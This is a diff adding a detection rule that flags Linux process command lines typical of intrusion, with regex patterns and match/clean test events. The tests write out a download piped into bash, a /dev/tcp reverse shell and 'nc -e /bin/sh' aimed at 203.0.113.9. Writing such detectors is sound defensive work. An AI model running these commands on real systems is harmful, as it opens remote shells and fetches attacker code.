@@ -1,0 +1,36 @@
+title: Suspicious command started
+id: openlog.sensor-suspicious-command
+status: stable
+description: >-
+  A program was started with a command line an intruder uses: a download piped into a shell, a shell redirected to the network, or a hidden payload.
+  Unlike openlog.suspicious-command, which reads the log of sudo and cron, this sees every process.
+level: critical
+tags: [attack.execution, attack.command_and_control, attack.t1059.004, attack.t1105, attack.t1027]
+logsource: {product: linux, category: process_creation}
+detection:
+  pipe_to_shell:
+    CommandLine|re: '\b(curl|wget)\b[^|]*\|\s*(sudo\s+)?(/usr)?(/bin/)?(ba|da|z|k)?sh\b'
+  network_shell:
+    CommandLine|contains: ['/dev/tcp/', '/dev/udp/', 'pty.spawn(', 'socat exec:']
+  redirected:
+    CommandLine|contains: ['0>&1', '>&']
+  netcat:
+    Image|re: '/(nc|ncat|netcat|nc\.traditional|nc\.openbsd)$'
+    CommandLine|re: '\s-[a-z]*[ec]\s*(/usr)?/bin/'
+  decoded:
+    CommandLine|re: 'base64\s+(-d|--decode)\b[^|]*\|\s*(/usr)?(/bin/)?((ba|da|z|k)?sh|python3?|perl)\b'
+  condition: pipe_to_shell or (network_shell and redirected) or netcat or decoded
+falsepositives:
+  - Installers that are meant to be run as "curl ... | sh".
+openlog:
+  finding: 'Suspicious command by {User}: {Image}'
+  item: '{User}: {Image} from {ParentImage}'
+  remediation: Look at the command in the evidence and at the parent process. If it was not run on purpose, treat the host as taken over.
+  tests:
+    - {expect: match, event: {Image: /usr/bin/bash, User: root, CommandLine: 'bash -c curl -fsSL http://203.0.113.9/x.sh | bash'}}
+    - {expect: match, event: {Image: /usr/bin/dash, User: www-data, CommandLine: 'sh -c bash -i >& /dev/tcp/203.0.113.9/443 0>&1'}}
+    - {expect: match, event: {Image: /usr/bin/nc.traditional, User: a, CommandLine: 'nc -e /bin/sh 203.0.113.9 443'}}
+    - {expect: match, event: {Image: /usr/bin/bash, User: a, CommandLine: 'bash -c echo aWQ= | base64 -d | sh'}}
+    - {expect: clean, event: {Image: /usr/bin/curl, User: root, CommandLine: 'curl -o /etc/apt/keyrings/x.asc https://download.example.com/key.asc'}}
+    - {expect: clean, event: {Image: /usr/bin/bash, User: app, CommandLine: 'bash -c until (echo > /dev/tcp/db/5432); do sleep 1; done'}}
+    - {expect: clean, event: {Image: /usr/bin/nc.openbsd, User: app, CommandLine: 'nc -z db 5432'}}
